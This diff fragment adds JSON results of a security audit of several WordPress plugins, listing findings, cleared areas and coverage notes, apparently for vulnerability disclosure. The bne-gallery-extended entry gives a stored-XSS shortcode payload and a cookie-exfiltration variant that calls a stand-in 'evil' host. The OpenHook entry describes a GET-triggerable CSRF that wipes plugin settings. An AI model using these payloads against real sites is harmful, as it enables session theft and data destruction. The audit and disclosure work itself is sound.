+            "entry_point": "generate_general_page (options-general.php?page=openhook&tab=general)",
+            "sink": "delete_options('current')/delete_options('legacy')/import_old_options()/import_k2_hook_up_options() via update_option/delete_option",
+            "summary": "The OpenHook 'Manage Options' dispatch runs destructive state-changing operations directly from $_REQUEST with NO nonce/CSRF token. Requesting options-general.php?page=openhook&tab=general with uninstall_openhook=1 (or cleanup_openhook / upgrade_openhook / k2_hook_up_import) irreversibly deletes or overwrites ALL stored OpenHook customizations. Each op only calls current_user_can('edit_themes') (authorization is present) but there is no check_admin_referer, so it is a classic CSRF. Because it reads $_REQUEST, the trigger works as a GET (img/link), so a cross-site page can force a logged-in admin to wipe every hook customization.",
+            "exploitability": "Attacker controls the request parameters (uninstall_openhook/cleanup_openhook/upgrade_openhook/k2_hook_up_import). Precondition: an authenticated edit_themes (administrator) victim must load the attacker's page/link while logged in (UI:R). Guards present: current_user_can('edit_themes') inside each helper (blocks anonymous direct hits) — but NO nonce/referer check at all in the plugin (grep for nonce/check_admin_referer returns nothing). The hook-content SAVE path is NOT affected: it goes through WP Settings API options.php which enforces manage_options + a settings nonce, so there is no CSRF-to-stored-PHP/RCE — only data destruction/overwrite of openhook_* options.",
+            "vdp_eligible": "yes-patchstack — CSRF (CWE-352) leading to irreversible deletion/overwrite of plugin configuration; admin interaction required, moderate impact",
+            "needs_dynamic": false,
+            "confidence": "high"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "eval() RCE sinks (index.php:311 execute_action, inc/shortcodes.php:33 [php], inc/openbox.inc:38 OpenBox)",
+            "why_fp": "All three eval attacker-uncontrolled-at-runtime content: execute_action evals openhook_* option values saved ONLY via WP Settings API (options.php enforces manage_options + settings nonce); the [php] shortcode is gated by author_can(get_the_ID(),'edit_themes') and blocked under DOING_AJAX; OpenBox requires the Thesis 2 framework and admin skin editing. No unauth/low-priv/CSRF path reaches the stored content, so by-design admin PHP, not a vuln."
+          },
+          {
+            "area": "SQL injection",
+            "why_fp": "No $wpdb, ->query, ->prepare, or any raw SQL anywhere in the plugin; all persistence is get_option/update_option/get_post_meta. Zero SQL surface."
+          },
+          {
+            "area": "PHP Object Injection",
+            "why_fp": "No unserialize/maybe_unserialize of any request-derived data; options are stored/read as arrays via the options API. No gadget entry."
+          },
+          {
+            "area": "SSRF ([snap] shortcode, inc/shortcodes.php:75)",
+            "why_fp": "URL is passed through wp_http_validate_url() and then embedded as an <img src> to the s.wordpress.com/mshots screenshot service; the server itself never performs an HTTP fetch of the attacker URL, so no server-side request / read-back."
+          },
+          {
+            "area": "Reflected/Stored XSS",
+            "why_fp": "Custom hook names sanitized by preg_replace('/[^\\p{L}\\p{N}\\-\\_]/u','',...) before becoming array keys echoed in form; $_GET['tab'] is esc_attr'd in the wrapper div and only reaches generate_hook_page() through a strict switch whitelist (else falls to 'general'); stored action bodies are esc_textarea'd in the admin form. No low-priv-injectable value reaches an unescaped HTML sink."
+          },
+          {
+            "area": "Arbitrary file write (index.php:342 install_openbox put_contents)",
+            "why_fp": "Writes wp-content/thesis/boxes/openbox/box.php from the fixed bundled inc/openbox.inc via WP_Filesystem, gated on activation/upgrade and get_filesystem_method()==='direct'. Neither the path nor the content is attacker-controlled."
+          },
+          {
+            "area": "phpinfo() disclosure (inc/admin.php:508)",
+            "why_fp": "generate_phpinfo_page() is only reachable inside set_up_admin_page() which wp_die()s unless current_user_can('edit_themes'); admin-only server-info display by design, no lower-privilege reach."
+          }
+        ],
+        "notes": "SSRF: checked [snap] — wp_http_validate_url + client-side wordpress.com mshots img, no server fetch, cleared. SQLi: no $wpdb/raw SQL at all, cleared. XSS: hook-name sanitization + esc_attr on $_GET['tab'] (whitelisted switch) + esc_textarea on stored actions; no low-priv reachable unescaped sink, cleared. RCE: three eval() sinks are all admin/by-design — the option SAVE path goes through WP Settings API (options.php = manage_options + settings nonce), [php] is author_can+non-AJAX gated, OpenBox needs Thesis 2; no unauth/CSRF path to inject eval'd content, so the missing-nonce CSRF only reaches DELETE/overwrite of options, not code injection. Upload: none. The single real defect is CSRF (CWE-352) on generate_general_page's $_REQUEST dispatch (inc/admin.php:309-328): no nonce on uninstall/cleanup/upgrade/k2-import, causing irreversible destruction/overwrite of all OpenHook customizations; authorization (edit_themes) is present so it is admin-victim CSRF, GET-triggerable via $_REQUEST. Residual doubt: impact is data-loss/integrity of plugin config, not privesc/RCE; a WPScan submission might rate it low, but Patchstack accepts CSRF-to-destructive-action. No wp_ajax_nopriv/admin_post_nopriv/REST routes exist; unauth surface is limited to 4 init-hook callbacks (upgrade/i18n/execute_hooks/register_shortcodes) and 4 content shortcodes."
+      },
+      {
+        "slug": "woocommerce-extra-fee-option",
+        "entrypoints_unauth": 0,
+        "findings": [
+          {
+            "vuln_class": "reflected_xss",
+            "file": "wc-extra-fee-option.php",
+            "line": 217,
+            "entry": "unauth",
+            "entry_point": "admin settings page settings_page_extra_fee_option (submenu page-slug wc-extra-fee-option)",
+            "sink": "echo $actionurl into <form action=\"...\"> where $actionurl = $_SERVER['REQUEST_URI'] (set line 207)",
+            "summary": "$_SERVER['REQUEST_URI'] is echoed unescaped (no esc_url/esc_attr) into the form action attribute on the plugin settings page.",
+            "exploitability": "Attacker crafts a URL like /wp-admin/admin.php?page=wc-extra-fee-option&\"><script>... The value is reflected verbatim into a double-quoted attribute. GUARDS/LIMITS: the page callback only executes for manage_options users (WP enforces the add_submenu_page capability before rendering), so the victim must be a logged-in administrator; and modern browsers percent-encode \" < > in the URL, so a delivered clicked-link payload arrives as %22%3E and does NOT break out of the attribute. Not reliably exploitable through a normal browser navigation. No nonce is required to render the page (GET), but no lower-privilege user can reach the sink.",
+            "vdp_eligible": "no  - admin-only page render (manage_options) + browsers percent-encode quotes in REQUEST_URI, so attribute breakout via a delivered link is not reliable; venues reject admin-context REQUEST_URI reflected XSS on these grounds",
+            "needs_dynamic": false,
+            "confidence": "low"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "Stored XSS via extra_fee_option_label / cost / minorder (line 172 unsanitized $_POST -> line 233/239/261 echoed unescaped into value attributes; also fee label at line 141/144)",
+            "why_fp": "Setting the option requires manage_options AND a valid check_admin_referer nonce (line 169), and the reflected output is only rendered on the same manage_options-gated settings page. Admin-to-admin self stored-XSS, no privilege boundary crossed. The cart fee label (add_fee) shown to customers is escaped by WooCommerce cart/checkout templates (esc_html), so no frontend XSS. Not VDP-eligible."
+          },
+          {
+            "area": "Arbitrary options write via update_option (line 183)",
+            "why_fp": "The option NAME is a key from the hardcoded $this->options_extra_fee_option array (6 fixed plugin-internal names: extra_fee_option_enabled/label/type/cost/taxable/minorder), never attacker-controlled. Only the value comes from $_POST. No WP-core option (users_can_register/default_role/etc.) can be written. Also gated by manage_options + nonce."
+          },
+          {
+            "area": "CSRF on settings save (form POST processing, line 167-188)",
+            "why_fp": "check_admin_referer(\"woocommerce-extra-fee-option\") at line 169 validates a nonce before any update_option. Nonce is minted (line 208) only on the manage_options-gated settings page, so it does not invert into an unauth defect. Properly protected."
+          },
+          {
+            "area": "Frontend woo_add_extra_fee on woocommerce_cart_calculate_fees (line 118)",
+            "why_fp": "Unauth-reachable (any visitor's cart triggers it) but processes NO request input - it only reads admin-set options and calls $woocommerce->cart->add_fee(). No sink reached with attacker data."
+          },
+          {
+            "area": "SQLi / POI / RCE / SSRF / file upload / file read-delete",
+            "why_fp": "None present in the codebase: no $wpdb or raw SQL, no unserialize, no eval/system/exec/preg_replace-e, no curl_*/wp_remote_*/file_get_contents(http), no move_uploaded_file/wp_handle_upload, no file open/unlink with attacker path. Single 434-line file, no includes/requires of other code."
+          }
+        ],
+        "notes": "Single-file plugin (wc-extra-fee-option.php, 434 lines); the other files are images/CSS/translations only. Attack surface is essentially nil for unauth/low-priv: no wp_ajax(_nopriv)/admin_post/REST/shortcode/init handlers exist, and the sole input-processing path (the settings form) is double-gated by manage_options (add_submenu_page cap) + check_admin_referer nonce. SSRF: no HTTP client calls at all (no curl/wp_remote/fopen-http) - not present. SQLi: no $wpdb/SQL anywhere - not present. RCE: no eval/system/exec/dynamic-include - not present. Upload: no $_FILES/move_uploaded_file/wp_handle_upload - not present. XSS: multiple unescaped echoes exist (REQUEST_URI at line 217; extra_fee_option_label/cost/minorder at lines 233/239/261) but all are either admin-only render (reflected, browser-quote-encoding mitigated) or admin-set-and-admin-viewed (stored self-XSS) - no cross-privilege XSS. The one reported finding (REQUEST_URI reflected XSS) is a genuine code defect but low-confidence/low-severity and likely not VDP-eligible. Residual doubt: minimal - the codebase is small enough to fully read; no obfuscation or hidden entry points."
+      },
+      {
+        "slug": "acf-clone-repeater",
+        "entrypoints_unauth": 0,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "acf/input/admin_head hook -> acf_clone_repeater_admin_head()",
+            "why_fp": "Only registered hook in the plugin. It is an ACF-Pro admin-side action that fires solely while rendering ACF field-input UI in wp-admin (requires a privileged admin/editor context, not unauth-reachable). The callback emits a fixed <style> CSS block with no variable interpolation and no request data, so nothing attacker-controlled reaches any sink."
+          },
+          {
+            "area": "Input handling / superglobals",
+            "why_fp": "Grep across the whole plugin finds zero uses of $_GET/$_POST/$_REQUEST/$_COOKIE/$_SERVER/$_FILES, php://input, or getallheaders(). There is no input parsing at all, so SQLi/XSS/SSRF/upload/POI have no source."
+          },
+          {
+            "area": "Dangerous sinks",
+            "why_fp": "No wpdb/SQL, unserialize, eval/system/exec, curl_*/wp_remote_*, file_get_contents/fopen/include/require of dynamic data, update_option, wp_insert_user/set_role/add_cap, or upload handling anywhere in the file. No sink exists to reach."
+          }
+        ],
+        "notes": "Whole plugin is one 36-line file (acf-duplicate-row.php); other files are README.md, readme.txt, .rt-meta.json. Only functional code: a guarded function hooked to acf/input/admin_head that prints static CSS. SSRF: no HTTP client calls (curl/wp_remote/file_get_contents) at all -> none. SQLi: no wpdb/queries and no input -> none. XSS: output is a hardcoded <style> block with no interpolation, and the hook is admin-render-only -> none. RCE/POI: no eval/system/exec, no unserialize, no dynamic include/require -> none. File upload: no $_FILES/wp_handle_upload/move_uploaded_file -> none. Zero unauth entry points; the single hook is admin-side and inert. No CLAUDE.md/AGENTS.md/.cursorrules injected instructions present in the target. Honest empty result: 0 candidates, everything looked at, nothing left un-reviewed."
+      },
+      {
+        "slug": "acf-image-mapping-hotspots",
+        "entrypoints_unauth": 0,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "render_field() output in fields/acf-image_hotspots-v5.php:159-182 (potential stored/reflected XSS)",
+            "why_fp": "All emitted variables are escaped: $img_label/$field_name/$field_value via esc_attr(); $x/$y are derived by explode(',', $field_value) from the already-esc_attr'd value and land inside a style attribute where quotes are entity-encoded, so no attribute break-out. Runs ONLY on the ACF field-edit/post-edit admin screen, and the value is post meta that requires edit_posts to store. At most admin self-XSS/CSS noise, not an unauth or low-priv sink."
+          },
+          {
+            "area": "include_once('fields/acf-image_hotspots-v' . $version . '.php') in acf-image-hotspots.php:82 (potential LFI/path traversal)",
+            "why_fp": "$version is the parameter of the ACF hook callback include_field_types(), fired by acf/include_field_types (no args -> defaults to 4, then the 5!=version guard returns before include) / acf/register_fields. It is never populated from any HTTP request/superglobal, so the path segment is not attacker-controlled. No traversal."
+          },
+          {
+            "area": "acf-FIELD_NAME-v4.php entire file",
+            "why_fp": "Unmodified ACF v4 boilerplate template with literal FIELD_NAME placeholders. It is never included at runtime (the loader only includes the v5 file, and only when $version==5), so it is dead code with no reachable behavior."
+          }
+        ],
+        "notes": "Target is a ~0.1 ACF field-type add-on (3 PHP files, ~2000 installs). It registers an image-coordinate custom field for ACF v5; it contains NO request-handling entry points whatsoever. Five-class coverage: (1) SSRF - LOOKED, 0 candidates: no curl_*/wp_remote_*/fsockopen/file_get_contents(http) anywhere; no outbound HTTP at all. (2) SQLi - LOOKED, 0 candidates: no $wpdb, no queries, no DB access in plugin code. (3) XSS - LOOKED, 1 candidate CLEARED: render_field() emits only esc_attr()-escaped values on the admin edit screen (edit-capability gated); no unauth/stored reflection. (4) RCE - LOOKED, 0 candidates: no eval/system/exec/preg_replace-e/call_user_func on input; the sole include_once uses an internally-set $version (4 or 5), not request input; no unserialize (POI n/a). (5) File upload/delete/read - LOOKED, 0 candidates: no $_FILES, move_uploaded_file, wp_handle_upload, unlink, fopen/fwrite. Also checked privesc/options/auth-bypass/CSRF: no update_option, update_user_meta, wp_insert_user, set_role, add_cap, wp_set_auth_cookie, nonce logic, or any admin-post/ajax/REST/shortcode handler. Zero unauth-reachable entry points; zero real superglobal reads (only docblock-comment mentions of $_POST). Residual doubt: none material - the plugin's server-side code has no attacker-reachable input path, so there is nothing to confirm dynamically. Genuine findings=[] (empty because nothing real was found, not because classes were skipped)."
+      },
+      {
+        "slug": "bne-gallery-extended",
+        "entrypoints_unauth": 0,
+        "findings": [
+          {
+            "vuln_class": "stored_xss",
+            "file": "bne-gallery-extended.php",
+            "line": 129,
+            "entry": "contributor",
+            "entry_point": "post_gallery filter -> gallery_shortcode_hijack ([gallery display=\"carousel\"] shortcode)",
+            "sink": "wp_add_inline_script('roundabout', ...) with raw $atts['autoplay'] concatenated into a JS object literal (built line 129, printed at line 147)",
+            "summary": "Contributor+ stored XSS via the unsanitized 'autoplay' [gallery] shortcode attribute injected directly into inline JavaScript. The 1.2.2 security patch only escaped the 'ids' attribute (esc_attr, lines 171/302) and missed 'autoplay', which remains unescaped in the latest version.",
+            "exploitability": "Attacker fully controls the shortcode attribute value. Line 123 does $autoplay=intval($atts['autoplay']) but that intval result only feeds the truthiness gate `if($autoplay)`; line 129 then appends the RAW $atts['autoplay'] into 'autoplayDuration: '.$atts['autoplay'].',' which becomes part of the roundabout({...}) options object emitted by wp_add_inline_script. Because the injection sits in a JS value position, payload [gallery display=\"carousel\" ids=\"1\" autoplay=\"1-alert(document.cookie)\"] yields the valid property `autoplayDuration: 1-alert(document.cookie),` (intval('1-...')=1 passes the gate) producing syntactically valid JS that executes on render; real exfil payload autoplay=\"1-(new Image().src='//evil/?c='+document.cookie)\". Only guard is the intval() truthiness gate on a separate variable; no esc_js/esc_attr/esc_html on the raw value at line 129. Requires ability to place a [gallery] shortcode in rendered content: a Contributor (lacking unfiltered_html) can save this because the shortcode text is not HTML and survives wp_kses_post; the script fires in an Editor/Admin browser when the pending post is previewed/reviewed (privilege escalation) or for all visitors if published by Author+. No unauth path (WP does not run shortcodes in comments).",
+            "vdp_eligible": "yes-patchstack (Authenticated Contributor+ Stored XSS accepted by Patchstack and WPScan; unpatched in latest 1.2.2)",
+            "needs_dynamic": true,
+            "confidence": "high"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "ids attribute XSS (lines 171, 302 - explode(',', esc_attr($atts['ids'])))",
+            "why_fp": "This is the vector patched in 1.2.2 (changelog: 'Security fix for XSS via the shortcode image ID's attribute'). esc_attr now wraps the value before it is placed in double-quoted HTML class attributes, so quotes/angle brackets are escaped and it cannot break out. Not a live finding."
+          },
+          {
+            "area": "columns / gutter attributes injected into inline JS and CSS (lines 230-231, 246, 258, 310)",
+            "why_fp": "Both pass through intval() before any use, so only integers reach the JS/CSS/HTML sinks. No injection possible."
+          },
+          {
+            "area": "size attribute (carousel line 120 sanitize_html_class; masonry line 229 esc_html)",
+            "why_fp": "sanitize_html_class strips to a safe class charset; the masonry path esc_html's it and only passes it as the size param to wp_get_attachment_image()/wp_get_attachment_link(), not into raw markup. No XSS."
+          },
+          {
+            "area": "shadow (intval, line 122), caption/responsive/orderby (esc_html + string equality compares)",
+            "why_fp": "shadow is intval; caption/responsive/orderby are esc_html'd and only used in == comparisons, never emitted raw. Safe."
+          },
+          {
+            "area": "$meta['caption'] output raw (lines 202, 336) from wp_prepare_attachment_for_js($id)",
+            "why_fp": "Caption text is DB-sourced (attachment post_excerpt), not the shortcode attacker's direct input; the attacker only chooses the attachment $id, and captions saved by non-unfiltered_html users are kses'd on save. Weak/secondary self-XSS at best, not a privilege-crossing sink."
+          },
+          {
+            "area": "SQLi / SSRF / RCE / arbitrary file upload-read-delete / POI / update_option / auth functions",
+            "why_fp": "grep across all files shows zero $wpdb, zero unserialize/eval/system/exec, zero file_get_contents/fopen/include of dynamic paths, zero curl_*/wp_remote_*, zero update_option, zero wp_insert_user/set_role/add_cap/wp_set_auth_cookie, zero $_FILES. None of these classes have any code surface in this plugin."
+          }
+        ],
+        "notes": "Plugin is 3 real files (bne-gallery-extended.php ~620 lines, index.php silence stub, roundabout.min.js asset). Attack surface is a single hook: add_filter('post_gallery', gallery_shortcode_hijack) plus wp_head static CSS and print_media_templates (admin-only, static). NO wp_ajax(_nopriv)/admin_post/register_rest_route/add_shortcode/init handlers and NO superglobal reads, so entrypoints_unauth=0. SQLi: no $wpdb/SQL anywhere - none. SSRF: no curl_*/wp_remote_*/fetch of any URL - none. RCE: no eval/system/exec/include-of-dynamic-path/unserialize - none. Upload: no $_FILES/wp_handle_upload - none. POI: no unserialize + no gadget - none. XSS is the only class with surface: one confirmed high-confidence Contributor+ stored XSS via the 'autoplay' carousel attribute at line 129 (raw concat into wp_add_inline_script JS), which the 1.2.2 patch missed while fixing the sibling 'ids' vector. needs_dynamic=true: trivially confirmable by saving [gallery display=\\\"carousel\\\" ids=\\\"1\\\" autoplay=\\\"1-alert(document.cookie)\\\"] and rendering the post. Residual doubt: minimal - the injection sits in a JS value position so a valid-expression payload (leading digit satisfies the intval gate) executes without breaking script syntax."
+      },
+      {
+        "slug": "embedly",
+        "entrypoints_unauth": 0,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "wp_ajax_embedly_update_option handler (embedly.php:251) — attacker-controlled $_POST['key']/$_POST['value'] passed to embedly_save_option, looks like arbitrary option write / privesc",
+            "why_fp": "Registered as wp_ajax_ only (NOT nopriv), so authenticated. Guarded by wp_verify_nonce('embedly_update_option_nonce') AND current_user_can('manage_options'). The sink embedly_save_option (embedly.php:515) re-checks manage_options, applies sanitize_key() + sanitize_text_field(), and the update_option() target name is HARD-CODED to 'embedly_settings' — $_POST['key'] only becomes a nested array key inside that one plugin-internal option, never a WP-core option name. No privesc, no arbitrary option write."
+          },
+          {
+            "area": "wp_ajax_embedly_save_account (embedly.php:169) and wp_ajax_embedly_save_api_key (embedly.php:203) — read $_POST['api_key']/$_POST['analytics_key']",
+            "why_fp": "Both are wp_ajax_ (authed) and each checks wp_verify_nonce('embedly_save_account_nonce') then current_user_can('manage_options') before any use. Values stored via sanitize_text_field into embedly_settings only. No unauth/low-priv reach."
+          },
+          {
+            "area": "SSRF — embedly_acct_has_feature() wp_remote_get (embedly.php:490)",
+            "why_fp": "URL host/path are hard-coded 'https://api.embed.ly/1/feature?feature=...&key=...'; only $feature (fixed literal 'card_details') and $key (admin-supplied api key) are appended as query-string values — attacker cannot control host, scheme, or path. Reachable only through the two manage_options+nonce gated handlers. Response is json_decode'd to a boolean feature flag, never echoed back to the caller, so no read-back. Not SSRF."
+          },
+          {
+            "area": "Nonce-leak inversion for the three admin AJAX handlers",
+            "why_fp": "The nonces (embedly_update_option_nonce, embedly_save_account_nonce) are minted only in embedly_localize_config (embedly.php:361), which runs on admin_enqueue_scripts and is gated by $screen->id === embedly_settings_page — i.e. only rendered on the Embedly settings screen, itself add_menu_page'd with 'manage_options'. Nonces are never printed on any page reachable by lower-privilege or public users, so the handlers do not invert into an unauth defect."
+          },
+          {
+            "area": "Stored XSS via api key value output — get_value_embedly_api_key (embedly.php:635) echoes embedly_options['key'] inside value=\"...\" and sanitize_text_field does not encode double-quotes",
+            "why_fp": "The 'key' value can only be written by a manage_options user through a nonce-gated AJAX call. An admin storing a quote-breaking payload that renders on their own admin-only settings page is not a privilege-boundary crossing (admins can already execute arbitrary JS/PHP). No unauth or low-priv path to set the value. Note-worthy hygiene issue (should esc_attr on output) but not VDP-eligible. get_onclick_analytics_button (embedly.php:659) has the same admin-only pattern and is additionally dead code (DEPRECATED, not called in the render path)."
+          }
+        ],
+        "notes": "Full manual review of the entire single-file plugin (embedly.php, 879 lines; the only PHP file). Entry points: init->i18n (loads textdomain, no request input), plugins_loaded->add_embedly_providers (registers an oembed provider from a hard-coded base URI + admin-set key, no request input), admin_menu/admin_enqueue (manage_options/screen gated), and three wp_ajax_ handlers. There are ZERO nopriv AJAX actions, ZERO REST routes, ZERO shortcodes, ZERO admin_post handlers, and no public forms (grep for nopriv|register_rest_route|add_shortcode|admin_post = NONE). All three state-changing AJAX handlers require BOTH a valid nonce and current_user_can('manage_options'), and the shared write sink re-checks manage_options + sanitizes + targets a single fixed option name.\\n\\nFive-class coverage: (1) SQLi — no $wpdb, no query() anywhere in the plugin; nothing to inject. Cleared. (2) RCE/POI — no unserialize, eval, call_user_func, create_function, system/exec, or dynamic include/require; no bundled gadget library. Cleared. (3) File upload/read/delete — no $_FILES handling, no fopen/fwrite/file_get_contents/file_put_contents/unlink/wp_handle_upload. Cleared. (4) SSRF — only outbound is wp_remote_get to a hard-coded api.embed.ly host, admin+nonce gated, no attacker-controlled destination, no read-back. Cleared. (5) XSS — only stored-data echoes are card_width (numerically sanitized via handle_width_input) and the api key (sanitize_text_field, admin-only storage, self-XSS on admin page); no reflected request-data echo, no unauth/low-priv write path. Cleared as not boundary-crossing. Residual doubt: none material — this is a well-guarded, small plugin. No dynamic verification needed; nothing is unauth-reachable to a sensitive sink."
+      },
+      {
+        "slug": "icon-widget",
+        "entrypoints_unauth": 1,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "Shortcode icon_widget output (src/Shortcode.php:42-104) - potential stored/reflected XSS",
+            "why_fp": "Every attribute is escaped before output: classes/icon/size/align/weight/color/bg/padding/radius via esc_attr, title via esc_html, content/break via wp_kses_post, link via esc_url. heading is validated against a hardcoded whitelist (h1-h6/p/span/b/strong). style-attribute values (padding/radius not intval'd) are esc_attr'd so quotes/angle-brackets are encoded - at most contained CSS injection inside the style attribute, no attribute break-out, no script execution in modern browsers. Requires Contributor+ to author shortcode content. Not XSS."
+          },
+          {
+            "area": "Widget::render_admin LFI via require $config (src/Widget.php:166-172)",
+            "why_fp": "$config path built from get_option('icon_widget_settings')['font']. That option is written only via the settings page gated by add_options_page('manage_options') + options.php nonce. render_admin runs only inside the widget form (edit_theme_options / admin). Admin-only source, admin-only reach - no privilege boundary crossed; an admin can already execute PHP via the theme/plugin editor. Not a meaningful vuln."
+          },
+          {
+            "area": "Widget::widget() echo $html (src/Widget.php:83)",
+            "why_fp": "$html is $args['before_widget']/after_widget (theme-controlled) plus do_shortcode() of a string built from the widget instance, whose values are all sanitized in update() (sanitize_text_field/wp_kses_post/esc_url_raw/sanitize_html_class/sanitize_hex_color/intval). Admin-controlled and sanitized; no attacker-controlled unescaped output."
+          },
+          {
+            "area": "register_setting with no sanitize_callback (src/Settings.php:64)",
+            "why_fp": "Raw option array stored, but writing requires manage_options + settings_fields() nonce. Only ['font'] is consumed, feeding admin-only require + CSS enqueue. Admin-only write of a plugin-internal option (not a WP-core option like users_can_register/default_role). Low value, not VDP-eligible."
+          },
+          {
+            "area": "Textdomain init hook (src/Textdomain.php:23) - only unauth-fired hook",
+            "why_fp": "add_action('init', load_textdomain) only calls load_plugin_textdomain with static plugin paths; no request input, no sink. Harmless."
+          }
+        ],
+        "notes": "Five-class coverage: SSRF - NONE (no curl_*/wp_remote_*/fsockopen/http file_get_contents anywhere; grep clean). SQLi - NONE (no $wpdb usage at all, no SQL). XSS - CHECKED and cleared: the only lower-privilege-reachable surface is the icon_widget shortcode; every output escaped (esc_attr/esc_html/wp_kses_post/esc_url) with heading whitelisted; padding/radius CSS injection is contained inside an esc_attr'd style attribute (no break-out, no JS exec). RCE/POI - NONE (no unserialize/eval/system/create_function; only require is the autoloader + an admin-only config include). Upload/file-delete/read - NONE (no $_FILES, wp_handle_upload, unlink, fopen/fwrite from request input). The plugin reads ZERO PHP superglobals and registers no AJAX/REST/admin_post/nopriv endpoints, so there is no unauthenticated or low-privilege path to any sensitive sink. Residual doubt minimal - attack surface fully enumerated; the sole public entry point is the fully output-escaped shortcode. findings=[] is an honest 0-candidates result, not unreviewed code."
+      },
+      {
+        "slug": "pdf-thumbnail-generator",
+        "entrypoints_unauth": 3,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "admin_options_page ?generate= action + settings save (line 92-205)",
+            "why_fp": "Callback is registered via add_submenu_page(..., 'manage_options', ...), so WP enforces the manage_options capability before it runs. The generate action is additionally guarded by wp_verify_nonce(_wpnonce,'generate_pdf_thumbs') (line 95) and the settings POST by check_admin_referer('save_these_settings','settings_nonce') (line 130). Not reachable unauth or low-priv."
+          },
+          {
+            "area": "SQL query in generate loop (line 102)",
+            "why_fp": "SELECT ID FROM {wpdb->posts} WHERE post_type='attachment' AND post_mime_type='application/pdf' contains zero user input; entirely static. Not SQLi. Also admin+nonce gated."
+          },
+          {
+            "area": "update_option (line 138)",
+            "why_fp": "Fixed option name 'pdf_thumbnail_generator_settings' (plugin-internal, not a WP-core option). Values are intval()'d (max_width/max_height/quality) and type constrained to jpg|png. Admin+nonce gated. No attacker-controlled option name; weak sink."
+          },
+          {
+            "area": "generate_thumbnail Imagick readimage on uploaded PDF (line 207-278)",
+            "why_fp": "Hooked on add_attachment, which requires the upload_files capability (Author+), not unauth. filepath is get_attached_file() (WP-sanitized upload path); page_number is intval()'d from a code-level filter default 0. Any Imagick/Ghostscript RCE would be a server-dependency issue on core intended functionality, requires Author+, not a plugin code flaw. Not VDP-eligible."
+          },
+          {
+            "area": "delete()/unlink arbitrary-file-delete (line 291-297)",
+            "why_fp": "thumbnail_filepath is built in get_path() from the protected '_pdf_thumbnail' post meta, which the plugin itself sets to a sanitize_file_name()/wp_unique_filename() value at line 269. Underscore-protected meta, not settable by untrusted request input; no traversal reachable."
+          },
+          {
+            "area": "shortcodes pdf_thumbnail / pdf_thumbnail_url / pdf_clickable_thumbnail (line 27-49)",
+            "why_fp": "Take an 'id' attribute, gate on get_post_mime_type()==='application/pdf', emit img/a. All attributes pass array_map('esc_attr',...) (line 388) and the href uses wp_get_attachment_url() (DB value). No XSS/injection; reaches no sensitive sink."
+          },
+          {
+            "area": "wp_mime_type_icon filter using $_SERVER['REQUEST_URI'] (line 282)",
+            "why_fp": "REQUEST_URI is only used inside strpos() for a substring compare against '/wp-admin/upload.php'; not passed to any sink (no echo, query, or filesystem). No injection."
+          }
+        ],
+        "notes": "Single-file 399-line plugin, fully read. SSRF: none - no wp_remote_*, curl_*, fsockopen, or any outbound HTTP anywhere; no URL is fetched, so read-back SSRF is impossible. SQLi: the one $wpdb query (line 102) has no interpolated user input; no other queries exist. XSS: shortcode/img output is esc_attr()'d (line 388) and admin-page echoes use esc_html__/intval; the only $_SERVER use is a strpos comparison, not reflected. RCE: no eval/system/exec/unserialize of request data; the Imagick PDF processing (line 246-267) is core functionality requiring upload_files (Author+) plus a vulnerable server Ghostscript - a server-dependency issue, not a plugin-attributable unauth flaw. Upload/file-delete: the only unlink (line 295) uses a path derived from a plugin-set protected post-meta filename, not attacker-controlled, no traversal. The single privileged action (settings page) is correctly manage_options + nonce gated. No unauthenticated or low-privilege path reaches a sensitive sink. Residual doubt: only the Imagick/Ghostscript upload path could yield RCE on a mis-configured/outdated server, but it needs Author+ and is not plugin-attributable, so not treated as a finding. Verdict: no real exploitable vulnerability."
+      },
+      {
+        "slug": "plugin-groups",
+        "entrypoints_unauth": 0,
+        "findings": [
+          {
+            "vuln_class": "bac_B",
+            "file": "classes/class-rest.php",
+            "line": 160,
+            "entry": "authed_admin",
+            "entry_point": "REST POST /plugin-groups/save (rest_save_config)",
+            "sink": "save_sites_enabled() -> update_blog_option(main_site, CONFIG_KEY['sitesEnabled'])",
+            "summary": "On multisite, rest_save_config() calls save_sites_enabled($data['sitesEnabled']) UNCONDITIONALLY before the `$main_site_id !== $site_id` guard that strips sitesEnabled from the persisted config. The permission_callback only authorizes the caller for their own $data['siteID'], so a subsite administrator of an already-enabled site can overwrite the MAIN site's plugin-groups authorization list (which subsites may manage plugin groups).",
+            "exploitability": "Requires: (1) WordPress multisite, (2) attacker is admin (manage_options) of a subsite already in main_config['sitesEnabled'] so can_manage_site_config() passes, (3) attacker POSTs {\"siteID\":<own enabled subsite>,\"sitesEnabled\":[...]} to /wp-json/plugin-groups/save with a valid X-WP-Nonce. The guard `if ($main_site_id !== $site_id) unset($data['sitesEnabled'])` shows the intent to block exactly this, but save_sites_enabled() already committed the write to the main site. Impact is confined to the plugin's own management gate: attacker can add/remove which subsites may edit plugin-groups config; grants NO WP capability outside plugin-groups and reaches no sensitive sink (no users_can_register/default_role, no roles). Single-site installs (the vast majority) are unaffected — there the endpoint requires manage_options and the multisite branch never runs.",
+            "vdp_eligible": "no - multisite-only, requires enabled-subsite admin, horizontal authz confined to the plugin's own config gate; no capability gain, no sensitive sink. Effectively an A-type/self-referential authz gap, not VDP-range impact.",
+            "needs_dynamic": false,
+            "confidence": "medium"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "3 REST routes (save/load/add) in class-rest.php",
+            "why_fp": "All three permission_callbacks enforce a capability: single-site => current_user_can('manage_options'); multisite => can_manage_site_config() requiring manage_network_options OR (current_user_can_for_site(site,'manage_options') AND site in sitesEnabled). None are unauth/low-priv reachable, so config write / group add are admin-gated. REST cookie auth also needs the wp_rest nonce, blocking trivial CSRF."
+          },
+          {
+            "area": "SQL injection",
+            "why_fp": "No $wpdb usage anywhere (grep for $wpdb returns nothing). No raw queries, no ORDER BY/LIMIT/identifier interpolation. Zero candidates."
+          },
+          {
+            "area": "RCE / code exec",
+            "why_fp": "No eval/system/exec/assert/create_function/preg_replace-e. include/require are all internal: autoloader include of self-located class files (class names, not request input), includes/main.php, and a dev-only dev/dev-server-asset.php gated behind a .dev-server-running marker not shipped in the release."
+          },
+          {
+            "area": "PHP Object Injection",
